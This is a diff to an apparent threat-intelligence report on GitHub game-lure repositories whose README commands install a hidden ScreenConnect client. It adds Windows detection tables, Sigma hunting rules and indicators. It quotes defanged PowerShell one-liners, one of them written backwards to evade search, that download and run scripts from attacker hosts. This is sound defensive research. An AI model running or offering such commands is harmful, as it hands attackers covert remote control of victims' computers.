@@ -92,6 +92,14 @@ On 2026-12-11 the same search, with a longer history, returned scans from 2026-1
 
 The archives of `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs`, `gitsl[.]xyz`, `kernelscv[.]cfd`, `nkrnl[.]cfd` and `shcmd[.]cfd` were not analysed, and requests to the first six on 2026-12-12 got no file. On 2026-12-23 four repositories, one of them a fork, had a README command with `kernelscv[.]cfd` or `nkrnl[.]cfd`. The scripts of `cmcfd[.]cfd` and `shcmd[.]cfd` are described on the page about the [encrypted PowerShell kit](../encrypted-powershell-kit/).
 
+On 2026-12-27 two GitHub pages that offer GTA 6 for the PC had a command with one of these two hosts each. One is a repository and the other is the front page of an organisation. Both write the host name backwards, so a search for the host does not find them. This is the command of the repository:
+
+```
+"GTA6PC";iex (irm (-join "dfc[.]dmchs"[-1..-99]))
+```
+
+PowerShell turns the text around and joins it to `shcmd[.]cfd`. The word at the start only prints itself, as in the command of the Cyberpunk page.
+
 Nothing I found shows that the same people run both groups. `cmcfd[.]cfd` has nearly the same name as the ScreenConnect domains, was registered one day before them and answered the same `?t=setup` request, but its registrar, hosting and code are different.
 
 ![hand\-drawn board of two groups of hosts with their addresses and registration dates](images/24140c7eec0d.png)
@@ -111,17 +119,110 @@ The domains can be replaced, so also look for the client code in the service nam
 
 ## Detection
 
-These rows come from reading the ScreenConnect scripts and the installer and don't cover the second group of hosts. None of the rows was observed on a running Windows computer.
+These rows rest on reading the ScreenConnect scripts and the installer and don't cover the second group of hosts. None was observed on a running Windows computer or tested on recorded events of the attack.
 
-| Behaviour | Where to look | What it looks like |
-|---|---|---|
-| A downloaded script run from an administrator PowerShell window | PowerShell script-block logging, where it is switched on | `iex (irm cmcfd[.]stream?t=setup)`, or the same pattern with another host |
-| The script restarting itself to gain administrator rights | Process start records, `C:\Windows\Temp` | Only when started without those rights: a copy at `C:\Windows\Temp\CWInstall_*\Installer.ps1` started again with `-ExecutionPolicy Bypass` in a hidden window after each refusal |
-| Silent installation of a downloaded installer | Process start records, `C:\Windows\Temp` | `msiexec` with `/qn`, installer fetched from `sc[.]cmcfd[.]us`, log files whose names start with `cw_silent_` and `cw_msi_` |
-| Other ScreenConnect clients removed | Services list, the temporary folder of the user who ran it | Happens only after its own client is installed and spares ScreenConnect servers; logs `uninstall-others.log` and `uninstall-others-*.msi.log` |
-| Client hidden from installed programs | Registry, the client's uninstall entry | `SystemComponent` set to 1 |
-| New remote-control service | Windows services | `ScreenConnect Client (85bd2f1a18c85ac2)`, automatic start, also runs in Safe Mode with Networking |
-| Outbound remote-control connection | Firewall and DNS logs | `relay[.]cmcfd[.]us`, port 8041, as written in the installer settings; the name resolved to `185.161.209[.]195` on 2026-12-11 |
+### Endpoint artifacts
+
+| Log | Event ID | Field | Value |
+|---|---|---|---|
+| PowerShell Operational, script block logging on | 4104 | `ScriptBlockText` | `iex (irm cmcfd[.]stream?t=setup)` |
+| PowerShell Operational, script block logging on | 4104 | `ScriptBlockText` | `updatedatav.txt` and `gta6.ps1` in one script block |
+| PowerShell Operational, script block logging on | 4104 | `ScriptBlockText` | `ScreenConnect` and `SystemComponent` in one script block |
+| Sysmon | 11 | `TargetFilename` | `gta6.ps1` in the temporary folder of the user |
+| Sysmon | 1 | `CommandLine` | `-ExecutionPolicy Bypass` with `gta6.ps1` or with `C:\Windows\Temp\CWInstall_*\Installer.ps1`. The second form appears only when the script starts without administrator rights |
+| Sysmon | 1 | `Image`, `CommandLine` | `msiexec.exe` with `/qn` and `C:\Windows\Temp\ConnectWiseControl_` |
+| Sysmon | 11 | `TargetFilename` | Files in `C:\Windows\Temp` whose names start with `cw_silent_` or `cw_msi_` |
+| Sysmon | 11 | `TargetFilename` | `uninstall-others.log` or `uninstall-others-*.msi.log`, written after its own client is installed |
+| Sysmon | 13 | `Image`, `TargetObject`, `Details` | `powershell.exe` setting `SystemComponent` on an uninstall entry to `DWORD (0x00000001)` |
+| System | 7045 | `ServiceName` | `ScreenConnect Client (85bd2f1a18c85ac2)` |
+| Security, with service auditing on | 4697 | `ServiceName` | `ScreenConnect Client (85bd2f1a18c85ac2)` |
+| Windows file system | none | SHA-256 | `fe316d6dc918504afa5062c08a32dfd91a0518b3ef4b5d90d3f028810858addd`, the installer. The server may build a new one for each download |
+
+### Network artifacts
+
+| Log | Event ID | Field | Value |
+|---|---|---|---|
+| Sysmon | 22 | `QueryName` | `cmcfd[.]stream`, `sc[.]cmcfd[.]us` or `relay[.]cmcfd[.]us` |
+| Sysmon | 3 | `DestinationIp`, `DestinationPort` | `185.161.209[.]195` and `8041` |
+| Web proxy that reads encrypted traffic | none | URL | `cmcfd[.]stream/updatedatav.txt` |
+| Web proxy that reads encrypted traffic | none | URL | `sc[.]cmcfd[.]us/Bin/ScreenConnect[.]ClientSetup[.]msi` |
+
+### Repository artifacts
+
+| Where | What to match |
+|---|---|
+| README | `iex (irm` with `?t=setup` |
+| README | A box headed `Quick Install (PowerShell)` that names another game than the title |
+
+### Sigma rules
+
+PowerShell Hides a Program From the List of Installed Programs, experimental, a hunt for the `SystemComponent` row of Sysmon.
+
+```yaml
+title: PowerShell Hides a Program From the List of Installed Programs
+id: f2dfa2cb-0213-4b18-be0a-9418449f0f14
+status: experimental
+description: |
+    A hunt, no alert. PowerShell sets SystemComponent to 1 on an uninstall entry, so the program is left out of the list of installed programs.
+author: LOLHub
+date: 2026-12-26
+license: CC-BY-4.0
+tags:
+    - attack.defense-impairment
+    - attack.stealth
+    - attack.t1112
+    - attack.t1564
+    - lolhub.readme-paste-trap
+    - groundwork.github-game-lure-hidden-screenconnect
+logsource:
+    product: windows
+    category: registry_set
+    definition: Sysmon event 13, registry logging must cover the uninstall keys
+detection:
+    selection:
+        TargetObject|contains: '\CurrentVersion\Uninstall\'
+        TargetObject|endswith: '\SystemComponent'
+        Details: 'DWORD (0x00000001)'
+        Image|endswith: '\powershell.exe'
+    condition: selection
+falsepositives:
+    - Installation and packaging scripts that hide a helper entry on purpose
+level: low
+```
+
+Script Names a Remote Support Client and the Value That Hides a Program, experimental, a hunt for the third endpoint row.
+
+```yaml
+title: Script Names a Remote Support Client and the Value That Hides a Program
+id: fdc606da-a00e-4cdb-a7f4-bbed667a1c2a
+status: experimental
+description: |
+    A hunt, no alert. One script block names ScreenConnect and the registry value SystemComponent.
+    Windows leaves a program with that value out of the list of installed programs. Read what the script does with it.
+author: LOLHub
+date: 2026-12-26
+license: CC-BY-4.0
+tags:
+    - attack.stealth
+    - attack.command-and-control
+    - attack.t1219
+    - attack.t1564
+    - lolhub.readme-paste-trap
+    - groundwork.github-game-lure-hidden-screenconnect
+logsource:
+    product: windows
+    category: ps_script
+    definition: PowerShell script block logging must be switched on (event 4104)
+detection:
+    selection:
+        ScriptBlockText|contains|all:
+            - 'ScreenConnect'
+            - 'SystemComponent'
+    condition: selection
+falsepositives:
+    - Inventory and removal scripts of support teams that read the value and name the product
+level: low
+```
 
 ## Defense
 
@@ -154,7 +255,7 @@ The second script and the installer were not run and the remote-control service 
 
 ## Indicators
 
-You can find all 22 indicators for this case in [indicators.csv](indicators.csv).
+You can find all 23 indicators for this case in [indicators.csv](indicators.csv).
 
 | Indicator | Type | Role |
 | --- | --- | --- |
@@ -180,6 +281,7 @@ You can find all 22 indicators for this case in [indicators.csv](indicators.csv)
 | `Stratumuodolmen/valorant-hacks` | GitHub repository | lure repository |
 | `jerrykerol416/GTA6-Ported` | GitHub repository | lure repository |
 | `RogueJouninTower/gta-6-density` | GitHub repository | lure repository |
+| `GTA-6-Pc-Port-Download/.github` | GitHub repository | lure repository |
 
 ## Files
 
